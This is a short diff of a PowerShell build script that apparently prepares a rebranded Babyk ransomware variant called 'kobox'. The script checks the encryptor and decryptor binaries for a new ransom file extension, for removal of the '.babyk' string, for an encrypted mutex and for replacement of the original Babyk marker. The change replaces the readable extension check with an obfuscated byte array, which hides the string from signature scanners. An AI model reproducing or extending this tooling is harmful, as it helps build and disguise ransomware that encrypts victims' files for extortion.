@@ -96,6 +96,7 @@ if ($Stage -eq 'build') {
   }
   $wPepe  = [Text.Encoding]::Unicode.GetBytes('.kobox')
   $wBabyk = [Text.Encoding]::Unicode.GetBytes('.babyk')
+  $wExt = [byte[]](0x17,0,0x2B,0,0x28,0,0x2C,0,0x3A,0,0x24,0)
   $aMut   = [Text.Encoding]::ASCII.GetBytes((Get-Content $KOB_I)[0])
   $aSvc   = [Text.Encoding]::Unicode.GetBytes((Get-Content $KOB_I)[1])
   $aOld   = [Text.Encoding]::ASCII.GetBytes('HaveSexWith')
@@ -107,7 +108,7 @@ if ($Stage -eq 'build') {
   }
   foreach ($f in @("$R\windows\builder\e_win.bin","$R\windows\builder\d_win.bin")) {
     $b = [IO.File]::ReadAllBytes($f); $n = Split-Path $f -Leaf
-    if (-not (Has $b $wPepe))  { throw "$n missing .kobox" }
+    if (-not (Has $b $wExt))  { throw "$n missing .kobox" }
     $tx = Sect $b '.text'
     if (Has $tx $wBabyk)        { throw "$n still contains .babyk" }
     if (Has $tx $aMut)          { throw "$n mutex not encrypted" }
